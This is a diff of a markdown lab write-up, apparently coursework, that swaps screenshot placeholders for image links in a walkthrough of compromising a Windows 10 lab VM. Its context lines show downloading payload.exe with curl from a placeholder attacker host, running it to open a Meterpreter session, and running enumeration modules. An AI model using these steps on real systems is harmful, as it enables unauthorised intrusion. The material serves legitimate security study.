@@ -73,7 +73,7 @@ xfreerdp3 /u:champuser /p:<CHAMPUSER_PASSWORD> /v:<WINDOWS_10_VM_IP> /cert:ignor
 curl.exe -o C:\Users\champuser\Downloads\payload.exe http://<YOUR_IP>:8000/payload.exe
 ```
 
-&#91;SCREENSHOT: download command output / file confirmed on disk\]
+<img width="856" height="538" alt="image" src="https://github.com/user-attachments/assets/79381a5e-bcc1-462e-bdf0-04098ea088dd" />
 
 **Execution:**
 
@@ -81,11 +81,11 @@ curl.exe -o C:\Users\champuser\Downloads\payload.exe http://<YOUR_IP>:8000/paylo
 C:\Users\champuser\Downloads\payload.exe
 ```
 
-&#91;SCREENSHOT: command prompt showing execution with no GUI interaction, immediately followed by the session opening on Kali\]
+<img width="863" height="550" alt="image" src="https://github.com/user-attachments/assets/51a00a12-e7a6-4957-8982-2cd1e285c503" />
 
 ### 3.3 Session Established on C2
 
-&#91;SCREENSHOT: `sessions -l` / session opened output\]
+<img width="431" height="112" alt="image" src="https://github.com/user-attachments/assets/2a7cde1c-14ca-4c88-8e50-10140e6bd8c4" />
 
 **Session Field Breakdown:**
 
@@ -94,8 +94,7 @@ C:\Users\champuser\Downloads\payload.exe
 | ID | Unique session number, used to reference it in later commands |
 | Type | Agent type, meterpreter vs basic shell |
 | Information | Connection tuple, attacker IP:port -> target IP:port |
-| User | Windows account context the session runs under |
-| Host | Hostname of the compromised target |
+| Connection | Displays the IP and port of the outgoing connection to the attacker VM IP and port |
 
 ### 3.4 Foothold Verification (champuser)
 
@@ -103,7 +102,7 @@ C:\Users\champuser\Downloads\payload.exe
 getuid
 ```
 
-&#91;SCREENSHOT: output confirming session is champuser, not elevated\]
+<img width="272" height="51" alt="image" src="https://github.com/user-attachments/assets/b2798e13-8e7f-4462-bfa1-9bd91214d37c" />
 
 ---
 
@@ -119,7 +118,16 @@ getuid
 | ps | `ps` | \[FINDING — running processes; AV/EDR presence, injection targets\] |
 | checkvm | `run post/windows/gather/checkvm` | \[FINDING — confirms target is running in a VM\] |
 
-&#91;SCREENSHOT for each module output — one per row above\]
+<img width="272" height="51" alt="image" src="https://github.com/user-attachments/assets/1bd080ae-9ca2-4f85-ae45-4db99efbdd19" />
+
+<img width="255" height="41" alt="image" src="https://github.com/user-attachments/assets/7a1c2f54-f57e-47f9-b28d-e1daf4f67216" />
+
+<img width="198" height="169" alt="image" src="https://github.com/user-attachments/assets/2b773ee0-026d-427d-85df-455555aa70b1" />
+
+<img width="444" height="303" alt="image" src="https://github.com/user-attachments/assets/f9cf6e0c-0b36-46a7-975e-14a2185c58e2" />
+
+<img width="308" height="54" alt="image" src="https://github.com/user-attachments/assets/45e0a5d5-6a64-4405-86c0-d8fbe5024bda" />
+
 
 ### 4.2 Custom Enumeration Script
 
